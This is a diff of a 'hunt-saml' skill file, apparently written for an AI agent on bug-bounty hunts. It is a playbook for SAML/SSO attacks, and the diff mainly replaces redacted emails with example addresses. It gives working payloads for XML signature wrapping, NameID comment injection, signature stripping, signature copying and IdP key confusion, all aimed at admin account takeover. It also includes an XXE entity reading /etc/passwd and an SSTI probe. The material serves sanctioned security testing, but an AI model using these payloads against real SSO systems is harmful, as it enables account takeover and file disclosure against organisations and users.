@@ -1,6 +1,6 @@
 ---
 name: hunt-saml
-description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW) — modify Assertion while keeping Signature valid by relocating signed element, comment injection in NameID (<EMAIL-REDACTED><!--evil-->@attacker.com → some parsers see <EMAIL-REDACTED>), signature stripping (remove Signature element entirely, server should reject but doesn't), key confusion (signed by attacker's IdP, accepted by SP), audience-restriction not validated, replay attack (same Assertion accepted twice within validity window). Tools: SAML Raider Burp extension, samlmagic, manual XML manipulation. Detection: any /saml endpoint, /Shibboleth.sso, /sso/saml/, Microsoft ADFS endpoints. Validate: account takeover via altered NameID, admin role injection via altered AttributeStatement. Use when hunting SSO flows, when SAML AssertionConsumerService is reachable, when chaining IdP-trust to SP-impersonation."
+description: "Hunt SAML / SSO attacks. Patterns: XML Signature Wrapping (XSW) — modify Assertion while keeping Signature valid by relocating signed element, comment injection in NameID (admin@target.com<!--evil-->@attacker.com → some parsers see admin@target.com), signature stripping (remove Signature element entirely, server should reject but doesn't), key confusion (signed by attacker's IdP, accepted by SP), audience-restriction not validated, replay attack (same Assertion accepted twice within validity window). Tools: SAML Raider Burp extension, samlmagic, manual XML manipulation. Detection: any /saml endpoint, /Shibboleth.sso, /sso/saml/, Microsoft ADFS endpoints. Validate: account takeover via altered NameID, admin role injection via altered AttributeStatement. Use when hunting SSO flows, when SAML AssertionConsumerService is reachable, when chaining IdP-trust to SP-impersonation."
 version: 1.1.0
 revision_date: 2026-07-25
 license: MIT
@@ -20,10 +20,10 @@ cat recon/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
 
 ### Attack 1: XML Signature Wrapping (XSW)
 ```xml
-<!-- BEFORE: valid assertion by <EMAIL-REDACTED> -->
+<!-- BEFORE: valid assertion by user@company.com -->
 <saml:Response>
   <saml:Assertion ID="legit">
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>user@company.com</NameID>
     <ds:Signature><!-- Valid, covers ID=legit --></ds:Signature>
   </saml:Assertion>
 </saml:Response>
@@ -32,10 +32,10 @@ cat recon/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
      App processes the FIRST assertion found = evil. -->
 <saml:Response>
   <saml:Assertion ID="evil">
-    <NameID><EMAIL-REDACTED></NameID>  <!-- Attacker-controlled -->
+    <NameID>admin@company.com</NameID>  <!-- Attacker-controlled -->
   </saml:Assertion>
   <saml:Assertion ID="legit">
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>user@company.com</NameID>
     <ds:Signature><!-- Valid --></ds:Signature>
   </saml:Assertion>
 </saml:Response>
@@ -43,12 +43,12 @@ cat recon/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
 
 ### Attack 2: Comment Injection in NameID
 ```xml
-<!-- Attacker registers/controls account: <EMAIL-REDACTED> -->
-<NameID><EMAIL-REDACTED><!---->.evil.com</NameID>
+<!-- Attacker registers/controls account: admin@company.com.evil.com -->
+<NameID>admin@company.com<!---->.evil.com</NameID>
 <!-- Signed canonical form (C14N without-comments strips the comment BEFORE
-     digest): "<EMAIL-REDACTED>" — the value the signature covers. -->
+     digest): "admin@company.com.evil.com" — the value the signature covers. -->
 <!-- App's XML processor also strips the comment but only reads the text node
-     UP TO the comment boundary: "<EMAIL-REDACTED>" — a DIFFERENT effective
+     UP TO the comment boundary: "admin@company.com" — a DIFFERENT effective
      identity than was signed. The discrepancy is the bug. -->
 <!-- Works when signer's C14N and app's text extraction disagree on comments.
      CVE-2017-11428 (Ruby-SAML / OneLogin), CVE-2016-5697. -->
@@ -58,7 +58,7 @@ cat recon/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
 ```
 1. Decode SAMLResponse: echo "BASE64" | base64 -d | xmllint --format - > saml.xml
 2. Delete the entire <Signature> element
-3. Change NameID to <EMAIL-REDACTED>
+3. Change NameID to admin@company.com
 4. Re-encode: base64 -w0 saml.xml  (POST binding = raw base64, NO compression; Redirect binding uses raw DEFLATE — not gzip)
 5. Submit — if server doesn't verify signature presence = admin ATO
 ```
@@ -75,9 +75,9 @@ cat recon/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
 ### Attack 5: NameID Manipulation
 ```
 Test these NameID values:
-- <EMAIL-REDACTED> (generic admin)
-- <EMAIL-REDACTED>
-- <EMAIL-REDACTED>
+- admin@company.com (generic admin)
+- administrator@company.com
+- support@target.com
 - Any email found in disclosed reports for this program
 - ${7*7} (SSTI if NameID gets rendered in a template)
 ```
@@ -118,8 +118,8 @@ Different XML parsers (libxml2, Xerces, MSXML, System.Xml in .NET) disagree on:
   namespace prefix expansion (xmlns:prefix vs inherited default namespace).
 - **Entity expansion order** — Internal entity vs external entity processing order in the parser
   pipeline can produce a post-parse DOM that differs from the pre-sign-verified canonical form.
-- **CDATA section handling** — `<NameID><![CDATA[<EMAIL-REDACTED>]]></NameID>` vs
-  `<NameID><EMAIL-REDACTED></NameID>` — some parsers strip CDATA, some keep it.
+- **CDATA section handling** — `<NameID><![CDATA[admin@company.com]]></NameID>` vs
+  `<NameID>admin@company.com</NameID>` — some parsers strip CDATA, some keep it.
 
 **Detection script:**
 ```bash
@@ -127,13 +127,13 @@ Different XML parsers (libxml2, Xerces, MSXML, System.Xml in .NET) disagree on:
 # If any variation produces a different NameID than what was signed → parser differential.
 
 # Variation 1 — Whitespace in element content
-echo "<saml:Assertion ID="legit"><NameID>  <EMAIL-REDACTED>  </NameID><ds:Signature>...</ds:Signature></saml:Assertion>" | base64
+echo "<saml:Assertion ID="legit"><NameID>  admin@company.com  </NameID><ds:Signature>...</ds:Signature></saml:Assertion>" | base64
 
 # Variation 2 — CDATA wrapping
-echo "<saml:Assertion ID="legit"><NameID><![CDATA[<EMAIL-REDACTED>]]></NameID><ds:Signature>...</ds:Signature></saml:Assertion>" | base64
+echo "<saml:Assertion ID="legit"><NameID><![CDATA[admin@company.com]]></NameID><ds:Signature>...</ds:Signature></saml:Assertion>" | base64
 
 # Variation 3 — Namespace redeclaration
-echo "<saml:Assertion xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion" ID="legit"><NameID><EMAIL-REDACTED></NameID><ds:Signature>...</ds:Signature></saml:Assertion>" | base64
+echo "<saml:Assertion xmlns:saml="urn:oasis:names:tc:SAML:2.0:assertion" ID="legit"><NameID>admin@evil.com</NameID><ds:Signature>...</ds:Signature></saml:Assertion>" | base64
 ```
 
 ### 6b. Multi-Signature / Signature Copy
@@ -146,7 +146,7 @@ Some SPs accept assertions with MULTIPLE `<ds:Signature>` elements. An attacker 
 <!-- Attacker copies a valid signature from any previously-seen SAML assertion -->
 <saml:Response>
   <saml:Assertion ID="evil">
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>admin@company.com</NameID>
     <AttributeStatement>
       <Attribute Name="Role"><AttributeValue>Administrator</AttributeValue></Attribute>
     </AttributeStatement>
@@ -174,7 +174,7 @@ libraries that added position-based or ID-based signature binding:
 # XSW2: Signature inside child element
 xsw2_payload = '''<saml:Response>
   <saml:Assertion ID="evil">
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>admin@company.com</NameID>
     <ds:Signature><!-- Copied valid signature --></ds:Signature>
   </saml:Assertion>
 </saml:Response>'''
@@ -185,7 +185,7 @@ xsw3_payload = '''<saml:Response>
     ...
   </saml:Assertion>
   <saml:Assertion ID="evil"><!-- Not referenced but processed first -->
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>admin@company.com</NameID>
   </saml:Assertion>
 </saml:Response>'''
 
@@ -210,7 +210,7 @@ validate `<Issuer>` or `<AudienceRestriction>`, the attacker-IdP-signed assertio
 ```bash
 # Test key confusion:
 # 1. Register as an IdP on a federated platform
-# 2. Sign an assertion for <EMAIL-REDACTED> with YOUR IdP's private key
+# 2. Sign an assertion for admin@company.com with YOUR IdP's private key
 # 3. POST to victim SP's AssertionConsumerService
 # 4. If SP accepts the assertion without checking Issuer = expected IdP → ATO
 ```
@@ -252,7 +252,7 @@ All 3 tests verify the skill is properly structured and ready for use.
 
 ## Related Skills & Chains
 
-- **`hunt-ato`** — SAML XSW with absent audience-restriction validation is the canonical SP-impersonation-of-admin chain. Chain primitive: XSW1 attack relocates signed assertion to a secondary position + injects evil assertion with `NameID=<EMAIL-REDACTED>` in primary position + SP processes first assertion (the evil one) + SP doesn't validate `<AudienceRestriction>` so an assertion intended for IdP-A is accepted by SP-B → admin ATO across federated tenant boundary.
+- **`hunt-ato`** — SAML XSW with absent audience-restriction validation is the canonical SP-impersonation-of-admin chain. Chain primitive: XSW1 attack relocates signed assertion to a secondary position + injects evil assertion with `NameID=admin@target.com` in primary position + SP processes first assertion (the evil one) + SP doesn't validate `<AudienceRestriction>` so an assertion intended for IdP-A is accepted by SP-B → admin ATO across federated tenant boundary.
 - **`hunt-auth-bypass`** — SAML signature-stripping is the textbook auth-bypass pattern; this skill provides the SAML mechanics, hunt-auth-bypass provides the broader bypass-discipline. Chain primitive: capture valid SAMLResponse → regex-strip `<ds:Signature>` element entirely → modify `<NameID>` to admin → re-encode base64 → POST to `/saml/acs` → SP wantAssertionsSigned=false silently accepts → admin session issued without any cryptographic challenge.
 - **`hunt-oauth`** — SAML-fronted OAuth issuers turn assertion-level bugs into token-level ATO. Chain primitive: SP issues OAuth bearer tokens after SAML assertion validation + XSW alters NameID to admin → SP's token endpoint issues OAuth token bearing admin claims → all downstream OAuth-scoped APIs (admin API, billing API, user-management API) grant admin access from a single forged assertion.
 - **`hunt-xxe`** — SAML assertions ARE XML; XXE in the assertion parser is a separate chain on top of XSW. Chain primitive: SAML parser without `disallow-doctype-decl` + `<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>` in assertion + `<NameID>&xxe;</NameID>` → SP renders/logs NameID → /etc/passwd contents leak in error response or audit log → file-read primitive on SAML SP infrastructure.
